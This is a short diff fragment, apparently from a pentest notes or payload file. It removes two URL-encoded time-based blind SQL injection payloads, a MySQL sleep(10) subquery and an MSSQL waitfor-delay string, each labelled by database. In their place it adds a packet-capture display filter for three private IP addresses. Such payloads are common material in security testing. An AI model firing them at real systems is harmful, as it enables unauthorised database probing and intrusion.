@@ -1,2 +1,1 @@
- '%2b(select*from(select(sleep(10)))a)%2b'  #for MySQL DatabBase
- '%20waitfor%20delay'0%3a0%3a30'-- #for MSSQL Database
+ip.addr == 10.173.209.32 || ip.addr == 10.175.235.182 || ip.addr == 10.175.235.183
